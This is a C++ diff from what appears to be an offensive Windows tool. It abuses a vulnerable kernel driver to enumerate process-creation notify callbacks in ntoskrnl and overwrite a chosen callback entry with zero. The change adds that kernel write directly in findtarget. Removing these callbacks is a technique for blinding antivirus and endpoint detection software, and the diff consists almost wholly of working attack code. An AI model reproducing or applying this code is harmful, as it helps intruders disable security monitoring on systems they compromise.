@@ -38,7 +38,7 @@ std::vector<DriverInfo> initdriverinfo() {
 }
 
 //enum drivers duhh
-UINT64 findtarget(VulnerableDriver& driver, UINT64 callbacklist, const kerneloffsets& offsets, const std::vector<DriverInfo>& driverlist) {
+void findtarget(VulnerableDriver& driver, UINT64 callbacklist, const kerneloffsets& offsets, const std::vector<DriverInfo>& driverlist) {
 	UINT64 printer;
 	int amount = -1;
 	int choice;
@@ -56,22 +56,24 @@ UINT64 findtarget(VulnerableDriver& driver, UINT64 callbacklist, const kerneloff
 			for (int j = 0; j < driverlist.size(); j++) {
 				if (printer >= driverlist[j].address && printer <= (driverlist[j].size + driverlist[j].address)) {
 					printf("#%d: Callback of %llx in %s\n", i, printer, driverlist[j].name);
-					array[i] = printer;
+					
 				}
 			}
 		}
+		array[i] = callbacklist;
 		callbacklist += 0x8;
+		
 	}
 
 	printf("Select callback to delete. Pick a number > 65 for other.  \n");
 	scanf_s("%d", &choice);
-	if (choice > sizeof(array)) {
-		printf("selected choice too big.\n");
-		return 0;
+	if (choice > 64) {
+		printf("selected choice not here.\n");
+		return;
 	}
 	printf("Deleting %llx\n", array[choice]);
-	return array[choice];
-
+	UINT64 zero = 0;
+	driver.Write(array[choice], zero);
 }
 
 UINT64 removecallback(VulnerableDriver& driver, const kerneloffsets& offsets) {
@@ -79,9 +81,7 @@ UINT64 removecallback(VulnerableDriver& driver, const kerneloffsets& offsets) {
 	//find offset at ntoskrnl to find the list
 	printf("Listing all callbacks for CreateProcessNotify: \n");
 	UINT64 notifylist = offsets.NTOSKRNLbase + offsets.PspCreateProcessNotifyRoutine;
-	UINT64 todelete = findtarget(driver, notifylist, offsets, driverlist);
-
-	
+	findtarget(driver, notifylist, offsets, driverlist);
 }
 
 
